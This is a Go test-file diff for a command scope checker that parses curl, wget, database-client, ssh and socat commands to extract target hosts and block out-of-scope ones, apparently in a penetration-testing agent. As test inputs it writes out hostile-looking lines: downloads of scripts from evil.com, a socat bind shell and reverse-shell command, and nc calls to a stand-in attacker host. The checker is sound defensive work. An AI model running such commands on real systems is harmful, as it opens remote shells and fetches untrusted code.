@@ -201,6 +201,221 @@ func TestCommandTargetsIPv4Forms(t *testing.T) {
 	}
 }
 
+func TestCommandTargetsCurlWget(t *testing.T) {
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"curl 2130706433/x", []string{"127.0.0.1"}},
+		{"curl evil.com/x", []string{"evil.com"}},
+		{"curl -s evil.com", []string{"evil.com"}},
+		{"curl 'evil.com?q=1'", []string{"evil.com"}},
+		{"curl user:pw@127.1:8080/x", []string{"127.0.0.1"}},
+		{"curl [::1]:8080/x", []string{"::1"}},
+		{"curl 0/x", []string{"127.0.0.1"}},
+		{"curl 0.0.0.0:9/", []string{"127.0.0.1"}},
+		{"curl --url evil.com/x", []string{"evil.com"}},
+		{"wget 127.1/x", []string{"127.0.0.1"}},
+		{"wget -qO- evil.com/x.sh", []string{"evil.com"}},
+		{"wget -nv -O out.py evil.com", []string{"evil.com"}},
+		{"curl -x 127.1:3128 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl -xproxy.example.net:3128 http://app.htb/", []string{"app.htb", "proxy.example.net"}},
+		{"curl --proxy user:pw@2130706433:8080 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --socks5-hostname 127.1:1080 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --resolve app.htb:80:2130706433 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --resolve app.htb:80:0.0.0.0 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --resolve app.htb:443:[::1],127.1 https://app.htb/", []string{"app.htb", "::1", "127.0.0.1"}},
+		{"curl --connect-to app.htb:443:evil.com:8443 https://app.htb/", []string{"app.htb", "evil.com"}},
+		{"curl --connect-to ::127.1: https://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --connect-to [::2]:443:127.1:5432 https://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --connect-to [::2]:443:[::1]:5432 https://app.htb/", []string{"app.htb", "::1"}},
+		{"curl --resolve [::2]:443:2130706433 https://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"wget -e use_proxy=yes -e http_proxy=127.1:3128 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"wget --execute=HTTPS-Proxy=evil.com:3128 https://app.htb/", []string{"app.htb", "evil.com"}},
+		{"env -i curl evil.com/x", []string{"evil.com"}},
+		{"sudo -u kali curl -s 2130706433/x", []string{"127.0.0.1"}},
+		{"sh -c 'curl evil.com/x'", []string{"evil.com"}},
+		{"timeout 5 wget -q 127.1/x", []string{"127.0.0.1"}},
+		{"curl -o out.py http://app.htb/", []string{"app.htb"}},
+		{"curl -sSLo out.sh http://app.htb/", []string{"app.htb"}},
+		{"curl -H 'Host: evil.com' http://app.htb/", []string{"app.htb"}},
+		{"curl --header 'X-Forwarded-For: evil.com' -A agent.io http://app.htb/", []string{"app.htb"}},
+		{"curl -d 'next=evil.com' -u admin:pw http://app.htb/", []string{"app.htb"}},
+		{"curl -d 'ip=1.2.3.4' http://app.htb/", []string{"app.htb", "1.2.3.4"}},
+		{"curl -e evil.com -b c.txt -c jar.io http://app.htb/", []string{"app.htb"}},
+		{"curl -w '%{http_code}' -X POST -T up.py http://app.htb/", []string{"app.htb"}},
+		{"curl --noproxy evil.com http://app.htb/", []string{"app.htb"}},
+		{"wget -O out.py -P dl.io -U agent.sh --header 'Host: evil.com' http://app.htb/", []string{"app.htb"}},
+		{"wget -D evil.com -r http://app.htb/", []string{"app.htb"}},
+		{"wget -e robots=off http://app.htb/", []string{"app.htb"}},
+		{"curl --proxy1.0 127.1:3128 http://app.htb/", []string{"app.htb", "127.0.0.1"}},
+		{"curl --doh-url https://2130706433/dns-query http://app.htb/", []string{"127.0.0.1", "app.htb"}},
+		{"curl --sessionid evil.com/x", []string{"evil.com"}},
+		{"curl --tftp-blksize 512 --sigalgs x.io tftp://app.htb/f", []string{"app.htb"}},
+		{"wget --ftps-fallback-to-ftp evil.com/x", []string{"evil.com"}},
+		{"wget --follow-tags a.io --start-pos 10 http://app.htb/", []string{"app.htb"}},
+		{"curl -K curl.cfg", nil},
+		{"wget -i urls.txt", nil},
+	} {
+		if got := newShellCommand(c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+// An unspecified address with a :port that ends it is checked as loopback
+// wherever it appears, unless it is the value of a bind flag; without a
+// port, or as part of a longer spec such as docker's host:port:port, it is
+// a bind address and not read.
+func TestCommandTargetsUnspecifiedWithPort(t *testing.T) {
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"psql postgres://u@x.test/db 0.0.0.0:5432", []string{"x.test", "127.0.0.1"}},
+		{"python3 client.py 0.0.0.0:5432", []string{"127.0.0.1"}},
+		{"redis-cli -u x 0.0.0.0:6379", []string{"127.0.0.1"}},
+		{"echo 'target=0.0.0.0:8080'", []string{"127.0.0.1"}},
+		{"sh -c 'python3 c.py 0.0.0.0:9'", []string{"127.0.0.1"}},
+		{`python3 -c 'import socket; socket.create_connection(("0.0.0.0", 5432))'`, []string{"127.0.0.1"}},
+		{`python3 -c 'import socket; s=socket.socket(); s.connect(("127.1",80))'`, []string{"127.0.0.1"}},
+		{`python3 -c 'import socket; s=socket.socket(); s.connect_ex(("evil.com", 443))'`, []string{"evil.com"}},
+		{"gunicorn -b 0.0.0.0:8000 app:app", nil},
+		{"gunicorn --bind=0.0.0.0:8000 app:app", nil},
+		{"gunicorn --bind '0.0.0.0:8000' app:app", nil},
+		{"docker run -p 0.0.0.0:8080:80 nginx", nil},
+		{"docker run --publish 0.0.0.0:8080 nginx", nil},
+		{"uvicorn app:app --host 0.0.0.0 --port 8000", nil},
+		{"mkdocs serve --dev-addr 0.0.0.0:8000", nil},
+		{"python3 client.py --host 0.0.0.0:5432", []string{"127.0.0.1"}},
+		{"python3 client.py --address=0.0.0.0:5432", []string{"127.0.0.1"}},
+		{"python3 client.py --addr 0.0.0.0:5432", []string{"127.0.0.1"}},
+		{"python3 manage.py runserver 0.0.0.0:8000", nil},
+		{"php -S 0.0.0.0:8000", nil},
+		{"ssh -D 0.0.0.0:1080 -N box.htb", []string{"box.htb"}},
+		{"ssh -L 0.0.0.0:8080:127.0.0.1:80 box.htb", []string{"127.0.0.1", "box.htb"}},
+		{"python3 -m http.server --bind 0.0.0.0 8000", nil},
+		{`python3 -c 'import socket; s=socket.socket(); s.bind(("0.0.0.0", 8000))'`, nil},
+		{"echo 0.0.0.0", nil},
+	} {
+		if got := newShellCommand(c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestCommandTargetsDatabaseClients(t *testing.T) {
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"psql -h 2130706433 -U postgres", []string{"127.0.0.1"}},
+		{"psql -h 0.0.0.0", []string{"127.0.0.1"}},
+		{"psql -h0 -p 5432 db", []string{"127.0.0.1"}},
+		{"psql --host=db.corp -c 'select 1'", []string{"db.corp"}},
+		{"psql -Atc 'select 1' -h 127.1", []string{"127.0.0.1"}},
+		{"psql -h db1.corp,127.1 app", []string{"db1.corp", "127.0.0.1"}},
+		{"psql 'host=127.1 dbname=app'", []string{"127.0.0.1"}},
+		{"psql -d 'hostaddr=2130706433 port=5432'", []string{"127.0.0.1"}},
+		{"psql 'host = 127.1 dbname=app'", []string{"127.0.0.1"}},
+		{"psql 'dbname=app hostaddr= 2130706433'", []string{"127.0.0.1"}},
+		{"psql 'postgresql:///app?host=127.1'", []string{"127.0.0.1"}},
+		{"psql 'postgres://u@db.corp/app?hostaddr=2130706433,10.1'", []string{"db.corp", "127.0.0.1", "10.0.0.1"}},
+		{"psql -d 'postgresql://db1.corp:5432,127.1:5433/app'", []string{"db1.corp:5432,127.1", "127.0.0.1", "db1.corp"}},
+		{"pg_dump -h 127.1 -Fc -f out.dump app", []string{"127.0.0.1"}},
+		{"pg_dumpall -h db.corp -f all.sql", []string{"db.corp"}},
+		{"pg_restore -h 127.1 -d app app.dump", []string{"127.0.0.1"}},
+		{"mysql -h 127.1 -u root -p", []string{"127.0.0.1"}},
+		{"mysql -uroot -psecret -h127.1 app", []string{"127.0.0.1"}},
+		{"mysql -p -h db.corp", []string{"db.corp"}},
+		{"mysql -phunter2.corp -h db.corp", []string{"db.corp"}},
+		{"mariadb --host 0 -P 3306", []string{"127.0.0.1"}},
+		{"mysql -e 'select 1' -h 2130706433", []string{"127.0.0.1"}},
+		{"redis-cli -h 0 ping", []string{"127.0.0.1"}},
+		{"redis-cli -h cache.corp -p 6380 -a pw get k", []string{"cache.corp"}},
+		{"mongosh 127.1/test", []string{"127.0.0.1"}},
+		{"mongosh --host rs0/db1.corp:27017,127.1:27018", []string{"127.0.0.1", "db1.corp"}},
+		{"mongo --eval 'db.x.find()' evil.com:27017/app", []string{"evil.com"}},
+		{"socat - TCP:2130706433:5432", []string{"127.0.0.1"}},
+		{"socat - tcp4:db.corp:5432,connect-timeout=5", []string{"db.corp"}},
+		{"socat STDIO OPENSSL:127.1:443,verify=0", []string{"127.0.0.1"}},
+		{"socat - TCP:[::1]:80", []string{"::1"}},
+		{"socat - SOCKS4A:127.1:evil.com:80", []string{"evil.com", "127.0.0.1"}},
+		{"socat TCP-LISTEN:8080,fork TCP:0:80", []string{"127.0.0.1"}},
+		{"socat - UDP-DATAGRAM:127.1:53,broadcast", []string{"127.0.0.1"}},
+		{"socat - udp4-datagram:evil.com:53", []string{"evil.com"}},
+		{"socat - IP-SENDTO:2130706433:47", []string{"127.0.0.1"}},
+		{"socat - IP6-DATAGRAM:[::1]:47", []string{"::1"}},
+		{"socat TCP-LISTEN:8080,fork EXEC:'nmap evil.com',pty", []string{"evil.com"}},
+		{`socat - SYSTEM:"curl 2130706433/x"`, []string{"127.0.0.1"}},
+		{"socat - EXEC:'sh -c \"nc evil.com 80\"'", []string{"evil.com"}},
+		{"sudo -u postgres psql -h 127.1", []string{"127.0.0.1"}},
+		{"env PGPASSWORD=x psql -h 127.1", []string{"127.0.0.1"}},
+		{"sh -c 'redis-cli -h 127.1 ping'", []string{"127.0.0.1"}},
+		{"timeout 5 socat - TCP:127.1:22", []string{"127.0.0.1"}},
+		{"psql -U app.io -d app.sh -f q.py", nil},
+		{"psql -h /var/run/postgresql app", nil},
+		{"mysql -u admin.io -D app.sh -e 'source x.py'", nil},
+		{"redis-cli -a evil.com ping", nil},
+		{"mongosh -f script.js app", nil},
+		{"socat TCP-LISTEN:8080,bind=0.0.0.0 -", nil},
+		{"socat -lf log.io - UNIX-CONNECT:/tmp/s", nil},
+	} {
+		if got := newShellCommand(c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+// socat ends an EXEC or SYSTEM command at a comma outside quotes, brackets
+// and \ escapes, and drops those before running it.
+func TestCommandTargetsSocatCommands(t *testing.T) {
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{`socat - 'EXEC:"curl evil.com"'`, []string{"evil.com"}},
+		{`socat - "EXEC:\"curl evil.com\""`, []string{"evil.com"}},
+		{`socat - 'SYSTEM:"echo a,b; curl evil.com"'`, []string{"evil.com"}},
+		{`socat - "SYSTEM:'echo a,b; curl evil.com'"`, []string{"evil.com"}},
+		{`socat - 'SYSTEM:echo a\,b; curl evil.com'`, []string{"evil.com"}},
+		{`socat - 'SYSTEM:echo {a,b}; curl evil.com'`, []string{"evil.com"}},
+		{`socat - 'SYSTEM:socat - "SYSTEM:curl evil.com"'`, []string{"evil.com"}},
+		{`socat - 'TCP:"evil.com":80'`, []string{"evil.com"}},
+		{"socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash", nil},
+		{"socat TCP:target.htb:4444 EXEC:'bash -li',pty,stderr,setsid,sigint,sane", []string{"target.htb"}},
+	} {
+		if got := newShellCommand(c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+		msg, _, err := checkCommand(context.Background(), &mockStore{inScope: []string{"target.htb"}}, 1, c.cmd, Workspace{})
+		if err != nil {
+			t.Fatalf("%q: %v", c.cmd, err)
+		}
+		if blocked := msg != ""; blocked != slices.Contains(c.want, "evil.com") {
+			t.Errorf("%q: blocked %v (%q)", c.cmd, blocked, msg)
+		}
+	}
+}
+
+func TestExtractTargetsUnspecifiedRunIsLinear(t *testing.T) {
+	s := "echo " + strings.Repeat("0.0.0.0:1,", 100000)
+	start := time.Now()
+	n := 0
+	extractTargets(s, Workspace{}, func(string) { n++ }, nil)
+	if d := time.Since(start); d > 2*time.Second {
+		t.Errorf("1 MB of 0.0.0.0:1 took %v", d)
+	}
+	if n == 0 {
+		t.Error("no target found")
+	}
+	var got []string
+	extractTargets("gunicorn "+strings.Repeat("x", 100)+" --bind 0.0.0.0:8000", Workspace{}, func(h string) { got = append(got, h) }, nil)
+	if slices.Contains(got, "127.0.0.1") {
+		t.Errorf("bind flag after a long word: got %v", got)
+	}
+}
+
 func TestCheckCommandIPv4Forms(t *testing.T) {
 	for _, c := range []struct {
 		cmd     string
@@ -226,6 +441,10 @@ func TestCheckCommandIPv4Forms(t *testing.T) {
 		{"python3 -m http.server --bind 0.0.0.0 8000", nil, false},
 		{"docker run -p 8080:80 nginx", nil, false},
 		{"echo 1.2.3 && sleep 3600", nil, false},
+		{"python3 c.py 0.0.0.0:5432", nil, true},
+		{"python3 c.py 0.0.0.0:5432", []string{"127.0.0.1"}, false},
+		{"gunicorn -b 0.0.0.0:8000 app:app", nil, false},
+		{"docker run -p 0.0.0.0:8080:80 nginx", nil, false},
 	} {
 		store := &mockStore{inScope: c.inScope}
 		msg, _, err := checkCommand(context.Background(), store, 1, c.cmd, Workspace{})
@@ -529,6 +748,22 @@ func TestCommandTargetsCurlGlobs(t *testing.T) {
 		{"curl 'http://in.htb/{a,b}/[1-5].html'", []string{"in.htb"}, false},
 		{"curl 'http://[::1]:8080/'", []string{"::1"}, false},
 		{`curl 'http://in.htb/\{x\}'`, []string{"in.htb"}, false},
+		{"curl '{127.1,target.htb}/x'", []string{"127.0.0.1", "target.htb"}, false},
+		{"curl 'http://{127.1,target.htb}/x'", []string{"127.0.0.1", "target.htb"}, false},
+		{"curl --url 'https://{a,b}.evil.com:{80,443}/'", []string{"a.evil.com", "b.evil.com"}, false},
+		{"curl 'http://target.htb/{a,b}/[1-9].txt'", []string{"target.htb"}, false},
+		{"curl 'http://[fe80::1%25eth0]/x'", []string{"fe80::1%eth0"}, false},
+		{"curl '[1-2].evil.com/x'", nil, true},
+		{"curl 'http://10.0.0.[1-9]/'", nil, true},
+		{"curl 'http://[1-10:2].evil.com/'", nil, true},
+		{"curl 'http://{a,b/'", nil, false},
+		{"curl 'http://" + strings.Repeat("{a,b,c,d,e,f,g,h,i}", 3) + ".evil.com/'", nil, true},
+		{"sh -c \"curl '[1-2].evil.com/x'\"", nil, true},
+		{"curl -g '[1-2].evil.com/x'", nil, true},
+		{"curl -sg '{127.1,target.htb}/x'", []string{"127.0.0.1", "target.htb"}, false},
+		{"curl --globoff 'http://10.0.0.[1-9]/'", nil, true},
+		{"curl -o '[1-2].txt' http://target.htb/", []string{"target.htb"}, false},
+		{"curl -x '{a,b}.evil.com' http://target.htb/", []string{"target.htb"}, false},
 	} {
 		sc := newShellCommand(c.cmd, ws)
 		if got := sc.targets(); !c.limited && !slices.Equal(got, c.want) {
@@ -537,6 +772,11 @@ func TestCommandTargetsCurlGlobs(t *testing.T) {
 		if sc.hostsLimited != c.limited {
 			t.Errorf("%q: limited %v, want %v", c.cmd, sc.hostsLimited, c.limited)
 		}
+	}
+	store := &mockStore{inScope: []string{"10.0.0.1"}}
+	msg, _, err := checkCommand(context.Background(), store, 1, "curl 'http://10.0.0.[1-9]/'", Workspace{})
+	if err != nil || !strings.Contains(msg, "[] range") {
+		t.Errorf("range URL: got %q, %v", msg, err)
 	}
 }
 
